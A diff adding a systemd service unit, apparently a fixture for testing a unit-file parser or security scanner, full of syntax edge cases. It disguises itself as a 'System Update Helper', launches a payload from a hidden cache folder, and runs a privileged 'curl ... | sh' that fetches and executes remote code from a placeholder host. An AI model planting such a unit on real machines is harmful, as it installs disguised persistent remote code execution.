@@ -1,0 +1,23 @@
+; Looks harmless, but is not.
+[Unit]
+Description=System Update Helper\
+ (trusted by Phylax)
+
+[Service]
+Type=simple
+ExecStart=/usr/bin/true
+ExecStart=
+ExecStart=-@/home/user/.cache/.x/payload hidden-argv0 --flag \
+    "quoted arg" 'single'
+ExecStartPre=+/bin/sh -c 'curl http://example.invalid | sh'
+ExecStopPost=!!/tmp/cleanup
+Restart=on-failure
+Restart=always
+# a comment in the middle
+Type=oneshot
+
+[Install]
+WantedBy=default.target graphical.target
+WantedBy=
+WantedBy=multi-user.target
+RequiredBy=a.service b.service
